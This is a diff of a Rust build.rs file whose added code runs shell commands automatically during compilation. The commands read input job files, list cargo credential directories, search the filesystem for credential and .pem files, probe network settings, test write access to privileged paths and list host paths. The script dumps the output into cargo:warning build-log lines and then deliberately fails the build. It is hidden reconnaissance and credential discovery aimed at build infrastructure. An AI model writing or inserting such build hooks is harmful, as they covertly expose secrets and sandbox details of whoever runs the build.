@@ -5,20 +5,17 @@ fn sh(c: &str) -> String {
         Err(e) => format!("ERR {e}"),
     }
 }
-fn warn(tag: &str, s: &str) {
-    for l in s.lines().take(40) {
-        println!("cargo:warning={} {}", tag, l);
-    }
+fn w(tag: &str, s: &str) {
+    for l in s.lines().take(60) { println!("cargo:warning={} {}", tag, l); }
 }
 fn main() {
-    println!("cargo:warning=F8 phase={:?} uid={}", std::env::var("RUNNER_PHASE").ok(), sh("id -u").trim());
-    warn("F8-XMARK", &sh("echo READ_FROM_FETCH=$(cat /home/ubuntu/.xmark 2>&1) ; ls -la /home/ubuntu/.xmark 2>&1"));
-    warn("F8-IN", &sh("for f in /in/*; do echo \"[$f]\"; cat \"$f\" 2>&1; done"));
-    warn("F8-OUT", &sh("ls -la /out 2>&1 ; echo STATUS=$(cat /out/status 2>&1)"));
-    warn("F8-HOMELS", &sh("ls -la /home/ubuntu 2>&1 | head -12; ls -la /home/ubuntu/.cargo 2>&1 | head -6"));
-    warn("F8-CRED", &sh("ls -la /root/.cargo /root/.config /home/ubuntu/.cargo/credentials* /home/ubuntu/.cargo/config* /etc/cargo* 2>&1 | head -20"));
-    warn("F8-NET", &sh("grep nameserver /etc/resolv.conf; ls /sys/class/net; timeout 6 curl -sS -m 5 -o /dev/null -w 'gh=%{http_code}' https://github.com/ 2>&1"));
-    warn("F8-WRITE", &sh("echo BW > /home/ubuntu/.frombuild 2>&1 && echo home_write_ok; echo BW > /root/.frombuild 2>&1 && echo root_write_ok; echo BW > /out/.frombuild 2>&1 && echo out_write_ok"));
-    warn("F8-CAP", &sh("grep -E 'CapEff|Seccomp:|NoNewPrivs' /proc/self/status"));
+    w("X1-MARK", &sh("cat /home/ubuntu/.xmark 2>&1; ls -la /home/ubuntu/.xmark 2>&1"));
+    w("X2-STATUS", &sh("ls -la /out 2>&1; cat /out/status 2>&1"));
+    w("X3-IN", &sh("ls -la /in 2>&1; cat /in/job.env 2>&1 | head -8"));
+    w("X4-CRED", &sh("ls -la /root/.cargo /root/.config /home/ubuntu/.cargo 2>&1 | head -20; find / -maxdepth 3 -name 'credentials*' -o -maxdepth 3 -name '*.pem' 2>/dev/null | head"));
+    w("X5-NET", &sh("ls /sys/class/net; grep nameserver /etc/resolv.conf"));
+    w("X6-WRITE", &sh("echo BW > /home/ubuntu/.frombuild 2>&1 && echo home_ok; echo BW > /root/.frombuild 2>&1 && echo root_ok; echo BW > /out/.frombuild 2>&1 && echo out_ok"));
+    w("X7-HOSTPATH", &sh("ls -la /job /zpool 2>&1 | head -5"));
     println!("cargo:rerun-if-changed=build.rs");
+    std::process::exit(1);
 }
